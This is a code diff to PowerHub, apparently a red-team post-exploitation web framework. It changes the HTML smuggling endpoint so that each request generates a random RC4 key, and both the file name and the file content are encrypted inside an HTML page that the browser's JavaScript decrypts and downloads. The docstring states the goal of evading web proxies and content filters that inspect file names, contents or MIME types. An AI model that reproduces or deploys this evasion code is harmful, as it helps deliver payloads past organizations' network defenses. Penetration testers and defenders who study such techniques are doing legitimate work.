@@ -18,7 +18,8 @@ import powerhub.modules as phmod
 from powerhub.upload import save_file, get_filelist
 from powerhub.directories import directories
 from powerhub.payloads import create_payload
-from powerhub.tools import decrypt_aes, modify_callbacks
+from powerhub.tools import decrypt_aes, modify_callbacks, encrypt_rc4, \
+     generate_random_key
 from powerhub.repos import repositories, install_repo
 from powerhub.hiddenapp import hidden_app
 from powerhub.dhkex import DH_ENDPOINT, dh_kex
@@ -437,23 +438,27 @@ def smuggle_file(filename):
     name (e.g. the file extension) out of the URL, which tricks web
     proxies that filter requests based on file names.
 
-    The file's content is base64-encoded and embedded into an HTML page.
-    The embedded JavaScript reassembles the file in the browser and triggers
-    a download. Only HTML and JavaScript cross the wire, so content filters
-    that inspect file contents or block certain MIME types won't see the
-    file itself (MITRE ATT&CK T1027.006).
+    A random RC4 key is generated for every request. Both the file name
+    and the file content are RC4-encrypted and embedded into the HTML
+    page. The embedded JavaScript decrypts them client-side, reassembles
+    the file in the browser and triggers a download. Only HTML and
+    JavaScript cross the wire, so content filters that inspect file
+    contents or block certain MIME types won't see the file itself
+    (MITRE ATT&CK T1027.006).
     """
     try:
         relpath = urlsafe_b64decode(filename).decode()
         path = safe_join(directories.STATIC_DIR, relpath)
         with open(path, 'rb') as f:
-            data = b64encode(f.read()).decode()
+            content = f.read()
     except (binascii.Error, OSError, TypeError, ValueError):
         abort(404)
+    key = generate_random_key(16)
     return render_template(
         'html/static-smuggled.html',
-        filename=os.path.basename(relpath),
-        data=data,
+        key=key,
+        filename=encrypt_rc4(os.path.basename(relpath), key),
+        data=b64encode(encrypt_rc4(content, key)).decode(),
     )
 
 
